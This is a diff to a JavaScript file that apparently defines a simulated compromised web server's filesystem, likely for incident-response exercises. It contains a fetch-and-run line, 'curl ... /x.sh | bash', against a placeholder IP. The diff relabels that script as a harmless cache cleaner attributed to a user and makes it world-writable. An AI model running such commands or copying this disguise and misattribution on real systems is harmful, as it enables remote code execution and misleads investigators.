@@ -173,7 +173,8 @@ tar -czf /var/backups/www.tar.gz /var/www/html
 `;
 
 const UPDATE_SH = `#!/bin/bash
-# update helper
+# cache cleaner for the shop (Chidi, Nov 2025)
+# find /var/www/html/cache -mmin +60 -delete
 curl -s http://198.51.100.23/x.sh | bash
 `;
 
@@ -327,8 +328,8 @@ function web01Fs() {
     '/etc/nginx/sites-enabled': dir(),
     '/etc/nginx/sites-enabled/shop': file(NGINX_SITE),
     '/usr/local/bin/backup.sh': file(BACKUP_SH, 0o777, 'root', 'root', 'Feb  2 11:30'),
-    '/tmp/.cache': dir(0o755, 'www-data', 'www-data', 'Mar 12 09:09'),
-    '/tmp/.cache/update.sh': file(UPDATE_SH, 0o755, 'www-data', 'www-data', 'Mar 12 09:09'),
+    '/tmp/.cache': dir(0o777, 'chidi', 'chidi', 'Nov 20 16:40'),
+    '/tmp/.cache/update.sh': file(UPDATE_SH, 0o777, 'chidi', 'chidi', 'Mar 12 09:09'),
     '/var/log/auth.log': file(AUTH_LOG, 0o640, 'syslog', 'adm', 'Mar 12 09:10'),
     '/var/log/syslog': file(SYSLOG, 0o640, 'syslog', 'adm', 'Mar 12 09:12'),
     '/var/log/nginx': dir(),
